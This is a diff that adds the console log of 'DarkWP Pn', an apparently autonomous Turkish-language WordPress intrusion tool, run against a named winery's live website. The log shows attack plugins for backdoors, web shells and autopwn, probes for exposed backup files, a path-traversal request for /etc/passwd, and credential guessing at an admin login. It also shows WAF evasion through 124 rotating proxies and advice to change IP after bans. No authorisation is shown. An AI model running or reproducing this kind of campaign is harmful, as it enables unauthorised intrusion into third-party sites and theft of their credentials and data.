@@ -1,0 +1,246 @@
+[96m[1m
+  ____             _  __        __  ____
+ |  _ \  __ _ _ __| |/ /_      / / |  _ \ _ __
+ | | | |/ _` | '__| ' // | /| / /  | |_) | '_ \
+ | |_| | (_| | |  | . \__/ |/ /   |  __/| |_) |
+ |____/ \__,_|_|  |_|\_\    /_/    |_|   | .__/
+        Tam Otonom Sizma v21.0
+[0m
+[92mOOB: http://192.168.1.249:43163[0m
+[1mHedef:[0m https://www.rnwinery.co.il
+Log: darkwp_log_20261230_094942.log
+  [plugin] BasicAuthAgent
+  [plugin] BlindXSSAgent
+  [plugin] CSRFAgent
+  [plugin] DefaultPanelAgent
+  [plugin] DeserializationAgent
+  [plugin] ExternalToolsAgent
+  [plugin] FileUploadAgent
+  [plugin] RaceConditionAgent
+  [plugin] WPPluginAgent
+  [plugin] XXEOOBAgent
+  [plugin] ApiDeepAgent
+  [plugin] AuthSessionAgent
+  [plugin] ContentDiggerAgent
+  [plugin] JWTDeepAgent
+  [plugin] ParamMinerAgent
+  [plugin] PlannerGraphAgent
+  [plugin] AuthBypassDeepAgent
+  [plugin] AuthDiffAgent
+  [plugin] HPPAgent
+  [plugin] Log4ShellAgent
+  [plugin] NoSQLDeepAgent
+  [plugin] OAuthDeepAgent
+  [plugin] SSRFDeepAgent
+  [plugin] SmugglingAgent
+  [plugin] XXEDeepAgent
+  [plugin] DNSBruteAgent
+  [plugin] SourceMapAgent
+  [plugin] WaybackAgent
+  [plugin] ValidatorAgent
+  [plugin] AuthCrawlAgent
+  [plugin] MultiSessionIDORAgent
+  [plugin] SQLiChainAgent
+  [plugin] AttackChainAgent
+  [plugin] AutonomyAgent
+  [plugin] AdaptivePlannerAgent
+  [plugin] WordPressAutopwnAgent
+  [plugin] SensitiveDataAgent
+  [plugin] WPDeepAutopwnAgent
+  [plugin] PostExploitAgent
+  [plugin] CoordinationAgent
+  [plugin] WPPluginBackdoorAgent
+  [plugin] LFIChainAgent
+  [plugin] SQLiOutfileAgent
+  [plugin] SSRFGopherAgent
+  [plugin] MySQLPivotAgent
+  [plugin] HashCrackAgent
+  [plugin] RedisDeepAgent
+  [plugin] ReactorAgent
+  [plugin] LearningAgent
+  [plugin] JSEndpointAgent
+  [plugin] MobileApiAgent
+  [plugin] NotifyAgent
+  [plugin] WPPluginCVEAgent
+  [plugin] DeepVerifyAgent
+  [plugin] KnowledgeGraphAgent
+  [plugin] SubdomainExtraAgent
+  [plugin] WPUpdateCheckAgent
+  [plugin] HttpRetryAgent
+  [plugin] CloudBucketAgent
+  [plugin] GFAgent
+  [plugin] HygieneAgent
+  [plugin] KEVAgent
+  [plugin] PostureAgent
+  [plugin] WPHealthAgent
+  [plugin] AutoProxyAgent
+  [plugin] PTTAgent
+  [plugin] FaviconAgent
+  [plugin] PermutationAgent
+  [plugin] VhostAgent
+  [plugin] ZoneTransferAgent
+  [plugin] Soft404Agent
+  [plugin] AIPlannerAgent
+  [plugin] WPShellAgent
+  [plugin] WPWeakCredAgent
+  [plugin] WPLfiAgent
+[1m
+[A1] ReconAgent[0m
+  IP: [92m188.114.96.7[0m
+  Teknoloji: Server=cloudflare, WordPress
+  [94m[LOW][0m Server ifsasi [96m-> https://www.rnwinery.co.il[0m
+  WAF: [93mCloudflare[0m
+  [93m[HATA:requests][0m HTTPConnectionPool(host='www.rnwinery.co.il', port=8080): Max retries exceeded with url: / (Caused by ReadTimeoutError("HTTPConnectionPool(host='www.rnwinery.co.il', port=8080): Read timed out. (read timeout=3)"))
+  [93m[HATA:urllib][0m timed out
+  Acik portlar: [92m80, 443, 8443[0m
+  [93m[MEDIUM][0m Eksik Guvenlik Basliklari (5 adet) [96m-> https://www.rnwinery.co.il[0m
+  TLS: TLSv1.3
+  Sertifika: 51 gun
+  [rate] eszamanlilik 6 -> 4 (429/WAF)
+ [proxy-auto] 124 proxy hazir
+  [adapt] rate-limit/WAF algilandi -> yavasliyor (min_interval=0.50s)
+[1m
+[A2] CrawlAgent[0m
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /wp-content/uploads/wc-logs/?item=dwp0c5ce1 (Caused by ProtocolError('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')))
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /unique-sitemap.xml?file=dwp41cb11 (Caused by ProtocolError('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')))
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /wp-content/uploads/woocommerce_uploads/ (Caused by ProtocolError('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')))
+  114 nokta, 12 link, 0 login
+[1m
+[A7] LFIAgent[0m
+[1m
+[A23] WPAgent[0m
+  [94m[LOW][0m xmlrpc.php acik [96m-> https://www.rnwinery.co.il[0m
+  [94m[LOW][0m WordPress eklentisi: contact-form-7 [96m-> https://www.rnwinery.co.il/wp-content/plugins/contact-form-7/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: woocommerce [96m-> https://www.rnwinery.co.il/wp-content/plugins/woocommerce/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: elementor [96m-> https://www.rnwinery.co.il/wp-content/plugins/elementor/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: akismet [96m-> https://www.rnwinery.co.il/wp-content/plugins/akismet/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: wordpress-seo [96m-> https://www.rnwinery.co.il/wp-content/plugins/wordpress-seo/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: wordfence [96m-> https://www.rnwinery.co.il/wp-content/plugins/wordfence/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: all-in-one-seo-pack [96m-> https://www.rnwinery.co.il/wp-content/plugins/all-in-one-seo-pack/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: really-simple-ssl [96m-> https://www.rnwinery.co.il/wp-content/plugins/really-simple-ssl/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: jetpack [96m-> https://www.rnwinery.co.il/wp-content/plugins/jetpack/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: wp-super-cache [96m-> https://www.rnwinery.co.il/wp-content/plugins/wp-super-cache/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: duplicator [96m-> https://www.rnwinery.co.il/wp-content/plugins/duplicator/readme.txt[0m
+  [94m[LOW][0m WordPress eklentisi: updraftplus [96m-> https://www.rnwinery.co.il/wp-content/plugins/updraftplus/readme.txt[0m
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.bak
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.old
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php~
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.save
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.swp
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.txt
+  [95m[ADAY][0m digfile @ https://www.rnwinery.co.il/wp-admin/admin-ajax.php.orig
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (id)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (page)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (file)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (url)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (q)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (search)
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /product-sitemap.xml?s=1 (Caused by ReadTimeoutError("HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)"))
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (s)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (query)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (lang)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (cat)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (category)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (product)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (item)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (view)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (action)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (type)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (name)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (user)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (username)
+  [95m[ADAY][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml (email)
+ [soft404] soft=True len=722 status=200 title=''
+[1m
+[>] SIZMA DONGUSU (Q-learning)[0m
+  Toplam 27 aday
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.bak[0m
+  [~] sure butcesi doldu (sizma devam ediyor)
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.old[0m
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php~[0m
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /wp-admin/admin-ajax.php.save (Caused by ProtocolError('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')))
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.save[0m
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.swp[0m
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.txt[0m
+  [93m[EXPLOITED][0m Yedek/ek dosya acik [96m-> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.orig[0m
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Max retries exceeded with url: /product-sitemap.xml?s=..%2F..%2F..%2F..%2Fetc%2Fpasswd (Caused by ProtocolError('Connection aborted.', ConnectionResetError(104, 'Connection reset by peer')))
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [93m[!][0m paramdeep @ https://www.rnwinery.co.il/product-sitemap.xml sizilamadi -> sonraki
+  [profile] darkwp_profiles.json kaydedildi
+
+[A56] AdaptivePlannerAgent
+  [PLAN] stealth:medium, wp_deep:high
+  [PLAN] uygulandi
+
+[A60] WordPressAutopwnAgent
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=12)
+
+[A62] SensitiveDataAgent
+
+[A61] WPDeepAutopwnAgent
+  [wp] harvest -> harvest_www.rnwinery.co.il.json
+
+[A70] CoordinationAgent — paylasilan kara tahta:
+  [coord] categories: 4
+  [coord] urls: 20
+  [coord] exploited: 1
+  [ucb] bandit kaydedildi -> darkwp_ucb.json
+  [graph] attack_graph_www.rnwinery.co.il.json -> findings=22 endpoints=20 creds=0 backdoors=0
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='api.wordpress.org', port=443): Read timed out. (read timeout=12)
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:requests][0m HTTPSConnectionPool(host='www.rnwinery.co.il', port=443): Read timed out. (read timeout=10)
+  [ban?] baglanti tekrar kesiliyor -> IP degistirin (ucak modu/proxy)
+  [adapt] ardisik hata -> yavasliyor (min_interval=0.80s)
+  [93m[HATA:urllib][0m onceki hata 1 kez daha tekrarlandi
+  [93m[HATA:urllib][0m <urlopen error Tunnel connection failed: 502 Bad Gateway>
+  [96m[INFO][0m WP saglik: 5/13 kontrol OK [96m-> https://www.rnwinery.co.il[0m
+ [wp-health] 5/13 kontrol OK | hata=22 -> wp_health_www.rnwinery.co.il.json
+ [ptt] 6 gorev | {'done': 5, 'blocked': 1} | darkwp_ptt_www.rnwinery.co.il.json
+  [96m[INFO][0m Favicon hash: -116889277 [96m-> https://www.rnwinery.co.il/favicon.ico[0m
+  [93m[HATA:urllib][0m The read operation timed out
+ [ai] karar=continue | gorev=3 | probe=3
+ [cred] kullanici=5 sifre=49 | xmlrpc=kapali
+ [cred] login-url: https://www.rnwinery.co.il/rnwinerymanager/ (2 aday)
+ [cred] 5 deneme - zayif sifre bulunamadi
+  [93m[HATA:urllib][0m onceki hata 32 kez daha tekrarlandi
+  [93m[HATA:urllib][0m Remote end closed connection without response
+  [93m[HATA:urllib][0m The read operation timed out
+  [93m[HATA:urllib][0m onceki hata 2 kez daha tekrarlandi
+  [93m[HATA:urllib][0m Remote end closed connection without response
+  [93m[HATA:urllib][0m The read operation timed out
+ [lfi] 50 deneme - yok
+[1m
+[>] RAPOR[0m
+
+[92m=== OZET: https://www.rnwinery.co.il ===[0m
+  Bulgu:24 | Exploited:7 | Yeni:24 | Risk:100/100 | Istek:380
+  [91m>>[0m [Medium] Yedek/ek dosya acik -> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.bak
+  [91m>>[0m [Medium] Yedek/ek dosya acik -> https://www.rnwinery.co.il/wp-admin/admin-ajax.php.old
+  [91m>>[0m [Medium] Yedek/ek dosya acik -> https://www.rnwinery.co.il/wp-admin/admin-ajax.php~
+  [92mRaporlar: rapor_www.rnwinery.co.il_20261230_105229_26106.md | rapor_www.rnwinery.co.il_20261230_105229_26106.html | rapor_www.rnwinery.co.il_20261230_105229_26106.json | rapor_www.rnwinery.co.il_20261230_105229_26106.sarif[0m
